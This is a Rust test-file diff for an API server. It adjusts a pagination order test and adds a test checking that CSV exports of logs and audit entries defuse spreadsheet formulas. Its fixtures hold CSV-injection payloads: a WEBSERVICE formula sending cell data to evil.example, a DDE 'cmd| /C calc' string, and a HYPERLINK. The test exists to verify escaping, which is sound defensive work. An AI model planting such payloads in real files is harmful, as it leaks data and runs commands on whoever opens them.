@@ -134,7 +134,8 @@ async fn stats_are_the_callers_own_over_the_days_asked() {
     }
 }
 
-/// SQLite keeps whole seconds, so the rows of one second had no order a page could go on from.
+/// SQLite keeps whole seconds, so the rows of one second had no order a page could go on from. They have the one they came in,
+/// whatever their ids.
 #[tokio::test]
 async fn rows_of_one_moment_come_in_one_order_on_every_page() {
     let s = server().await;
@@ -152,7 +153,7 @@ async fn rows_of_one_moment_come_in_one_order_on_every_page() {
         for page in 1..=3 {
             pages.extend(s.ids(&format!("{list}?per_page=2&page={page}")).await);
         }
-        assert_eq!(pages, ["e", "d", "c", "b", "a"], "{list}");
+        assert_eq!(pages, ["c", "e", "a", "d", "b"], "{list}: the last that came first");
     }
 }
 
@@ -237,4 +238,42 @@ async fn every_list_says_how_many_rows_a_page_holds() {
     }
     let few = ["account/sessions", "keys", "oauth/grants", "orgs", "orgs/{id}/apps", "orgs/{id}/invitations", "orgs/{id}/members", "users"];
     assert_eq!(read_whole, few.map(|list| format!("/v1/{list}")));
+}
+
+/// What a customer calls a key, an end user or a tag was a formula on the computer of whoever opened the export.
+#[tokio::test]
+async fn an_export_has_no_formulas() {
+    let s = server().await;
+    s.request(ORG, "r1", 10, "'2026-10-01 10:00:00'").await;
+    s.sql(
+        r#"UPDATE request_logs SET end_user = '=WEBSERVICE("http://evil.example/?"&A2)', error = '-1+cmd|'' /C calc''!A0' WHERE id = 'r1';
+           INSERT INTO request_log_tags (request_id, tag) VALUES ('r1', 'shop;=1+1'), ('r1', '@SUM(1+1)');"#,
+    )
+    .await;
+    for (id, target) in [("a1", "=HYPERLINK(\"http://evil.example\")"), ("a2", "+1"), ("a3", "\t=1"), ("a4", "a\n=1"), ("a5", "plain"), ("a6", "-0.5")] {
+        let target = target.replace('\'', "''");
+        s.sql(&format!("INSERT INTO audit_log (id, actor_label, action, target_type, target_id, org_id, created_at) VALUES ('{id}', 'master-key', 'end_user.block', 'end_user', '{target}', '{ORG}', '2026-10-01 10:00:00')")).await;
+    }
+    let cells = |text: &str, column: &str| -> Vec<String> {
+        let mut file = csv::Reader::from_reader(text.as_bytes());
+        let at = file.headers().unwrap().iter().position(|name| name == column).unwrap_or_else(|| panic!("no {column}: {text}"));
+        file.records().map(|row| row.unwrap()[at].to_string()).collect()
+    };
+    let logs = s.get("/v1/logs?format=csv").await.text;
+    for (column, cell) in [
+        ("end_user", r#"'=WEBSERVICE("http://evil.example/?"&A2)"#),
+        ("error", "'-1+cmd|' /C calc'!A0"),
+        // Where a semicolon parts the cells, one begins behind it.
+        ("tags", "'@SUM(1+1),shop;'=1+1"),
+        ("cost_usd", "0.5"),
+        ("created_at", "2026-10-01T10:00:00+00:00"),
+    ] {
+        assert_eq!(cells(&logs, column), [cell], "{column}: {logs}");
+    }
+    let mut targets = cells(&s.get("/v1/audit?format=csv").await.text, "target_id");
+    targets.sort();
+    // A number is one, whatever sign it has.
+    assert_eq!(targets, ["\t'=1", "'=HYPERLINK(\"http://evil.example\")", "+1", "-0.5", "a\n'=1", "plain"]);
+    let row = &s.get("/v1/logs").await.body["data"][0];
+    assert_eq!((&row["end_user"], &row["tags"]), (&serde_json::json!("=WEBSERVICE(\"http://evil.example/?\"&A2)"), &serde_json::json!(["@SUM(1+1)", "shop;=1+1"])), "a program reads it as it is");
 }
